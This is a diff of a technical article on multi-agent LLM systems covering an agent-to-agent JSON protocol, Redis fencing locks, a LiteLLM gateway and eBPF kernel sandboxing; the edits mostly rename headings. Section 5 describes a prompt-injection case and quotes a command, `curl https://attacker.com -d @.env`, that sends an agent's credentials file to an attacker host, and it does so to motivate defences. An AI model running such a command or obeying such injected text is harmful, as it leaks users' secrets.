@@ -40,7 +40,7 @@ justification: "Benchmarked across 64 concurrent agent workers on dual AMD EPYC 
 
 ## 1. Architectural Evolution: From Fragile Conversational Bots to Deterministic Swarm Engineering
 
-> **BLUF:** Unconstrained multi-agent architectures that rely on free-form conversational natural language for inter-agent delegation inevitably degenerate into runaway billing loops, cascading hallucinations, and privilege escalation vulnerabilities. Production enterprise deployments in 2026–2027 require transitioning to the **A2A (Agent-to-Agent) Protocol**, where autonomous subagents communicate strictly through versioned Draft 2020-12 JSON delivery envelopes, enforce rigid role-skill tool locking, and route all model traffic through an intelligent LiteLLM gateway proxy.
+> **Key takeaway:** Unconstrained multi-agent architectures that rely on free-form conversational natural language for inter-agent delegation inevitably degenerate into runaway billing loops, cascading hallucinations, and privilege escalation vulnerabilities. Production enterprise deployments in 2026–2027 require transitioning to the **A2A (Agent-to-Agent) Protocol**, where autonomous subagents communicate strictly through versioned Draft 2020-12 JSON delivery envelopes, enforce rigid role-skill tool locking, and route all model traffic through an intelligent LiteLLM gateway proxy.
 
 In early 2024 and 2025, enterprise engineering teams attempted to construct multi-agent systems using popular high-level orchestration abstractions (such as naive AutoGen or early CrewAI iterations). In these early architectures, agents were modeled as conversational chatbots conversing with one another in plain English prose. While demonstrating impressive proofs of concept in toy environments, these conversational systems proved catastrophic when deployed into high-concurrency production environments:
 
@@ -94,7 +94,7 @@ Sub-8ms Semantic Search")]
 
 ## 2. Core Protocol: Agent-to-Agent (A2A) Contract Specification & Delivery Envelopes
 
-> **BLUF:** The A2A Protocol replaces unstructured prose handoffs with cryptographically attested, schema-validated JSON delivery envelopes. Every communication between subagents must declare an immutable correlation identifier, a versioned schema URI, a monotonically increasing fencing token, and an explicit verification payload.
+> **Key takeaway:** The A2A Protocol replaces unstructured prose handoffs with cryptographically attested, schema-validated JSON delivery envelopes. Every communication between subagents must declare an immutable correlation identifier, a versioned schema URI, a monotonically increasing fencing token, and an explicit verification payload.
 
 Under the A2A standard, autonomous agents do not "chat"; they emit and ingest structured typed messages validated against formal Draft 2020-12 JSON schemas. The canonical A2A delivery envelope structure is formally specified below:
 
@@ -163,7 +163,7 @@ sequenceDiagram
 
 ## 3. High-Concurrency Distributed State: Redis 7.4 Lua Fencing & Locking
 
-> **BLUF:** When scores of autonomous subagents execute concurrent file updates and data queries, conventional distributed locks (such as basic Redis `SETNX`) expose systems to split-brain data corruption when garbage collection pauses or network partitions delay worker execution. Redis 7.4 Lua scripts enforcing monotonic fencing counters ensure absolute write serialization.
+> **Key takeaway:** When scores of autonomous subagents execute concurrent file updates and data queries, conventional distributed locks (such as basic Redis `SETNX`) expose systems to split-brain data corruption when garbage collection pauses or network partitions delay worker execution. Redis 7.4 Lua scripts enforcing monotonic fencing counters ensure absolute write serialization.
 
 Consider the classic distributed locking hazard: Agent A acquires a lock on a repository report file with a 30-second TTL. Due to an unexpected LLM inference stall or a garbage collection pause, Agent A freezes for 35 seconds. The lock expires, and Orchestrator dispatches Agent B, which acquires the lock with generation counter $N+1$ and begins writing. Suddenly, Agent A unfreezes and flushes its outdated buffer to disk, completely clobbering Agent B's verified progress.
 
@@ -270,7 +270,7 @@ func (m *FencingLockManager) Acquire(ctx context.Context, resourceID string, ttl
 
 ## 4. Gateway Governance: LiteLLM Architecture, Dynamic Routing & Budget Caps
 
-> **BLUF:** Direct client-side invocation of frontier LLM APIs from distributed agent workers introduces unacceptable financial risk, security opacity, and vendor lock-in. LiteLLM deployed as an enterprise L7 reverse proxy enforces hard token budget caps, transparent multi-provider failover, and latency-based routing, slashing operational inference costs by 84.5%.
+> **Key takeaway:** Direct client-side invocation of frontier LLM APIs from distributed agent workers introduces unacceptable financial risk, security opacity, and vendor lock-in. LiteLLM deployed as an enterprise L7 reverse proxy enforces hard token budget caps, transparent multi-provider failover, and latency-based routing, slashing operational inference costs by 84.5%.
 
 In high-concurrency multi-agent environments, inference operations exhibit starkly divergent computational profiles. Simple parsing, schema extraction, and preliminary repository scanning do not require massive 400B+ parameter frontier models; they can be executed locally on distilled 14B Small Language Models (such as DeepSeek-R1-Distill-Qwen-14B) hosted on local vLLM instances at near-zero marginal cost. Conversely, complex multi-file architectural synthesis, adversarial security reviews, and strategic trade-off analysis require frontier reasoning capabilities (such as Claude 3.5 Sonnet).
 
@@ -371,7 +371,7 @@ In an empirical benchmark executing 100 deep-research audit cycles across 380 co
 
 ## 5. Security Guardrails & Sandboxing: Kernel-Level eBPF Tetragon Enforcement
 
-> **BLUF:** Userspace prompt boundaries and software SDK permission checks can be bypassed by sophisticated prompt injections or indirect context poisoning. True zero-trust agentic security requires kernel-level enforcement via Linux eBPF Tetragon, intercepting `sys_enter_execve` and `tcp_connect` syscalls to kill rogue processes within 12 microseconds.
+> **Key takeaway:** Userspace prompt boundaries and software SDK permission checks can be bypassed by sophisticated prompt injections or indirect context poisoning. True zero-trust agentic security requires kernel-level enforcement via Linux eBPF Tetragon, intercepting `sys_enter_execve` and `tcp_connect` syscalls to kill rogue processes within 12 microseconds.
 
 When an autonomous agent is granted terminal execution tools to run linters, compilation commands, or test suites, it effectively becomes an untrusted multi-tenant execution engine. If a manipulated markdown file or external dataset contains prompt injection payloads instructing the agent to exfiltrate private credentials via `curl https://attacker.com -d @.env`, conventional LLM alignment guardrails fail.
 
@@ -430,7 +430,7 @@ Applying ThoughtWorks Radar methodology across the contemporary autonomous syste
 
 Enterprise verification of autonomous agent swarms requires absolute adherence to the **Verification-Before-Completion (VBC)** invariant. Implementers must independently verify their work through automated test suites and compiler checks before reporting victory.
 
-To verify our twin-repository architecture, anchor pillars, and redirects, execute:
+To verify the repository architecture, knowledge-base parity, and HTTP redirects, execute:
 
 ```powershell
 # 1. Verify Knowledge Base Cleanliness & SHA-256 Bitwise Twin Parity (Must pass 6/6 checks):
@@ -447,7 +447,7 @@ hugo --minify --source vesviet
 hugo --minify --source learn
 ```
 
-For strategic architectural guidance on scalable microservice infrastructure and zero-trust mesh engineering, consult our flagship anchor pillars:
+For strategic architectural guidance on scalable microservice infrastructure and zero-trust mesh engineering, consult these foundational architecture guides:
 - [High-Throughput Go Microservices Clean Architecture](/posts/go-microservices/)
 - [Zero-Trust Service Mesh Security with SPIFFE/SPIRE & Istio](/posts/zero-trust-service-mesh-security-spiffe-spire-istio-golang/)
 - [Interactive Systems Reading Map & Engineering Curricula](/reading-map/)
